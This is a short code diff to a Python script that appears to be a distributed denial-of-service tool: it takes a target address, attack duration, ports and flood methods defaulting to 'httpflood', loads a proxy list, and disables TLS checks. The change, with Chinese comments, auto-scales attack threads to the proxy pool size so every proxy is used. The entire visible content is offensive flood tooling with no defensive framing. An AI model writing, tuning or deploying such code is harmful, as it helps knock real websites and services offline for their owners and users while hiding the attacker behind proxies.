@@ -14,7 +14,8 @@ import time
 HERE = os.path.dirname(os.path.abspath(__file__))
 TARGET = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1"
 DUR = int(sys.argv[2]) if len(sys.argv) > 2 else 600
-CONC = int(os.environ.get("ATK_CONC", "512"))
+_CONC_ENV = os.environ.get("ATK_CONC")
+CONC = int(_CONC_ENV) if _CONC_ENV else 0   # 0 = 按代理池大小自动放大
 PORTS = [int(x) for x in sys.argv[3].split(",") if x.strip().isdigit()] if len(sys.argv) > 3 else [80]
 METHODS = [x.strip() for x in sys.argv[4].split(",") if x.strip()] if len(sys.argv) > 4 else ["httpflood"]
 INFINITE = DUR <= 0
@@ -26,6 +27,10 @@ try:
         PROXIES = [l.strip() for l in f if l.strip()]
 except Exception:
     PROXIES = []
+
+if not CONC:
+    # 代理池有多少，线程就按池的 1/12 放大（至少 512，最多 2048），保证每个代理都被用到
+    CONC = max(512, min(2048, len(PROXIES) // 12 or 512))
 
 SSL_CTX = ssl.create_default_context()
 SSL_CTX.check_hostname = False
